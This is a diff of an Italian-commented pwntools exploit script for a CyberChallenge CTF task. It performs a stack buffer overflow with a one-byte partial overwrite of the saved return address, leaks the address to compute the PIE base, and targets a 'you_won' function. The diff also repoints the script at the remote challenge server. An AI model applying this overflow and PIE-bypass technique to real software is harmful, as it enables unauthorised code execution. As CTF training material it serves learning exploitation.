@@ -40,23 +40,20 @@ continue
 # Stripped:   No
 
 main_offset = 0x0000000000000942 # Offset del main dalla base
-ret2main_offset = 0x00000000000096E # Offset del punto di ritorno della funzione game() al main
-main_base_offset_from_ret2main = ret2main_offset - main_offset  # Distanza dal punto di ritorno al main fino alla base del main
-game_offset = 0x0000000000000a47
+call_game_offset = 0x000000000000969 # Offset della chiamata a game() nel main
 you_won_offset = 0x000000000000083a
-
 offset = 32
 
 payload = flat(
-    b"A"*offset + b"A"*8 + b"\x42"
+    b"A"*offset + b"A"*8 + b"\x69"
 )
 '''
-Mettendo b"\x42" sto sovrascrivendo l'ultimo byte del registro RIP (che salvato in little endian è il primo quindi) in modo da dire "sostituisci il byte '6E' con '42' (che è l'offset dell'inizio del main), in modo da dirgli di farmi tornare all'inizio del main per continuare l'attacco
+Mettendo b"\x69" sto sovrascrivendo l'ultimo byte del registro RIP (che salvato in little endian è il primo quindi) in modo da dire "sostituisci il byte '6E' con '69' (che è l'offset della chiamata a game()), in modo da dirgli di farmi tornare all'inizio di game per poter continuare l'attacco
 '''
 
-io = start()
+#io = start()
 
-# io = remote("luck.challs.cyberchallenge.it", 9133)
+io = remote("luck.challs.cyberchallenge.it", 9133)
 
 io.sendafter(b"Hi, what's your name? ", payload)
 
@@ -66,13 +63,13 @@ print(io.recvuntil(b"Let's see if you're lucky AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 
 new_return_raw = io.recvuntil(b"...\n", drop=True)
 
-main_add = u64(new_return_raw.ljust(8,b"\x00"))
+call_game = u64(new_return_raw.ljust(8,b"\x00"))
 
-main_add_hex = hex(main_add)
+call_game_hex = hex(call_game)
 
-print(f"Il nuovo indirizzo di ritorno è (nonchè base del main): {main_add_hex}")
+print(f"Il nuovo indirizzo di ritorno è (nonchè chiamata a game()): {call_game_hex}")
 
-ELF_base = main_add - main_offset
+ELF_base = call_game - call_game_offset
 
 you_won_add = ELF_base + you_won_offset
 
